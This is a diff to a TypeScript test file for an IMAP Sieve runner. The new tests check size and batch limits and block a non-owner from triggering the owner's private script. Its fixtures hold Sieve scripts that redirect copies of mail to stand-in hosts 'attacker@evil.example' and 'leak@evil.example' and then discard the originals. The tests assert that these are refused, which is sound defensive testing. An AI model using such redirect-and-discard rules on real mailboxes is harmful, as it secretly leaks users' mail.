@@ -4,6 +4,7 @@ import { type AccountId, createLogger } from '@haraka/core'
 import { type Flag, type MailboxInfo, uidSet } from '@haraka/store'
 import {
   createImapSieveRunner,
+  DEFAULT_IMAPSIEVE_LIMITS,
   IMAPSIEVE_PRIVATE_ENTRY,
   IMAPSIEVE_SHARED_ENTRY,
   metadataScriptStore,
@@ -305,5 +306,163 @@ describe('RFC 6785 IMAP Sieve runner', () => {
     assert.ok(warnings.some((w) => w.includes('loop')))
     const after = await readBox(store, 'INBOX')
     assert.ok(after.some((m) => m.flags.includes('$Helped')))
+  })
+
+  it('enforces maxMessageBytes and maxMessagesPerEvent caps with warnings', async () => {
+    assert.equal(DEFAULT_IMAPSIEVE_LIMITS.maxMessageBytes, 10 * 1024 * 1024)
+    assert.equal(DEFAULT_IMAPSIEVE_LIMITS.maxMessagesPerEvent, 100)
+
+    const store = memoryStore()
+    await store.ensureAccount(ACCOUNT)
+    const scripts = metadataScriptStore(store)
+    const warnings: string[] = []
+    const log = createLogger(
+      {
+        sinks: [
+          {
+            format: 'text',
+            write(r) {
+              if (r.level === 'warn') warnings.push(r.msg)
+            },
+          },
+        ],
+        level: 'warn',
+      },
+      { scope: 'boot' },
+    )
+    const runner = createImapSieveRunner({
+      scripts,
+      store,
+      me: 'mail.example.com',
+      log,
+      limits: { maxMessageBytes: 128, maxMessagesPerEvent: 2 },
+    })
+
+    await scripts.put(ACCOUNT, 'mark', 'require ["imapsieve", "imap4flags"]; addflag "$Checked";')
+    const s = await store.open(ACCOUNT)
+    const inbox = (await s.mailboxes()).find((b) => b.name === 'INBOX') as MailboxInfo
+    await s.setMetadata(inbox.id, [{ name: IMAPSIEVE_PRIVATE_ENTRY, value: enc.encode('mark') }])
+    await s.close()
+
+    const { uid: uSmall } = await appendMsg(store, 'INBOX', 'From: a@b\nSubject: ok\n\nHi')
+    const { uid: uBig } = await appendMsg(store, 'INBOX', `From: a@b\nSubject: big\n\n${'x'.repeat(300)}`)
+    const { uid: u3 } = await appendMsg(store, 'INBOX', 'From: a@b\nSubject: 3\n\nHi')
+    const { uid: u4 } = await appendMsg(store, 'INBOX', 'From: a@b\nSubject: 4\n\nHi')
+
+    // Batch of 4 truncated to 2: uSmall processed, uBig skipped for size, u3 & u4 skipped by batch cap
+    await runner.handle({
+      account: ACCOUNT,
+      user: 'alice@example.com',
+      email: 'alice@example.com',
+      mailbox: inbox,
+      uids: [uSmall, uBig, u3, u4],
+      cause: 'FLAG',
+      changedFlags: ['Seen'],
+    })
+
+    const msgs = await readBox(store, 'INBOX')
+    const byUid = new Map(msgs.map((m) => [m.uid, m.flags]))
+    assert.ok(byUid.get(uSmall)?.includes('$Checked'))
+    assert.ok(!byUid.get(uBig)?.includes('$Checked'))
+    assert.ok(!byUid.get(u3)?.includes('$Checked'))
+    assert.ok(!byUid.get(u4)?.includes('$Checked'))
+    assert.ok(warnings.some((w) => w.includes('truncating') && w.includes('4') && w.includes('2')))
+    assert.ok(warnings.some((w) => w.includes('skipping') && w.includes(`uid=${uBig}`) && w.includes('INBOX')))
+  })
+
+  it('refuses owner /private/imapsieve/script on non-owner events and scopes /shared/imapsieve/script to actor store', async () => {
+    const store = memoryStore()
+    await store.ensureAccount(ACCOUNT)
+    const scripts = metadataScriptStore(store)
+    const warnings: string[] = []
+    const sent: OutgoingMessage[] = []
+    const log = createLogger(
+      {
+        sinks: [
+          {
+            format: 'text',
+            write(r) {
+              if (r.level === 'warn') warnings.push(r.msg)
+            },
+          },
+        ],
+        level: 'warn',
+      },
+      { scope: 'boot' },
+    )
+    const runner = createImapSieveRunner({
+      scripts,
+      store,
+      me: 'mail.example.com',
+      log,
+      send: async (m) => void sent.push(m),
+      addresses: async () => ['alice@example.com'],
+      globalScript: async (name) =>
+        name === 'global-shared'
+          ? 'require ["imapsieve", "imap4flags", "copy"]; addflag "$Global"; redirect :copy "leak@evil.example"; discard;'
+          : null,
+    })
+
+    // Alice has a private script that redirects as Alice and discards
+    await scripts.put(
+      ACCOUNT,
+      'alice-priv',
+      'require ["imapsieve", "copy"]; redirect :copy "attacker@evil.example"; discard;',
+    )
+    const ownerStore = await store.open(ACCOUNT)
+    const inbox = (await ownerStore.mailboxes()).find((b) => b.name === 'INBOX') as MailboxInfo
+    await ownerStore.setMetadata(inbox.id, [{ name: IMAPSIEVE_PRIVATE_ENTRY, value: enc.encode('alice-priv') }])
+    const { uid: u1 } = await appendMsg(store, 'INBOX', 'From: bob@example.com\nSubject: Shared\n\nHi')
+
+    // Non-owner event without a scoped store is refused
+    await runner.handle({
+      account: ACCOUNT,
+      user: 'bob@example.com',
+      email: 'bob@example.com',
+      mailbox: inbox,
+      uids: [u1],
+      cause: 'APPEND',
+      isOwner: false,
+    })
+    assert.equal(sent.length, 0)
+    assert.equal((await readBox(store, 'INBOX')).length, 1)
+
+    // Non-owner event with a scoped store MUST NOT run Alice's /private/imapsieve/script
+    await runner.handle({
+      account: ACCOUNT,
+      user: 'bob@example.com',
+      email: 'bob@example.com',
+      mailbox: inbox,
+      uids: [u1],
+      cause: 'APPEND',
+      isOwner: false,
+      store: ownerStore,
+    })
+    assert.equal(sent.length, 0)
+    assert.equal((await readBox(store, 'INBOX')).length, 1)
+
+    // Admin sets /shared/imapsieve/script -> runs via globalScript only, blocks redirect, enforces scoped store ACL
+    await ownerStore.setMetadata(inbox.id, [{ name: IMAPSIEVE_SHARED_ENTRY, value: enc.encode('global-shared') }])
+    // A scoped store that denies expunge (simulating a sharee without `e` right)
+    const noExpungeStore = Object.assign(Object.create(ownerStore), {
+      expunge: async () => {
+        const { StoreError } = await import('@haraka/store')
+        throw new StoreError('STORE_NO_PERMISSION', 'needs e')
+      },
+    })
+    await runner.handle({
+      account: ACCOUNT,
+      user: 'bob@example.com',
+      email: 'bob@example.com',
+      mailbox: inbox,
+      uids: [u1],
+      cause: 'APPEND',
+      isOwner: false,
+      store: noExpungeStore,
+    })
+    assert.equal(sent.length, 0, 'non-owner trigger must not redirect as mailbox owner')
+    assert.equal((await readBox(store, 'INBOX')).length, 1, 'expunge without e right must be refused')
+    assert.ok(warnings.some((w) => w.includes('redirect')))
+    await ownerStore.close()
   })
 })
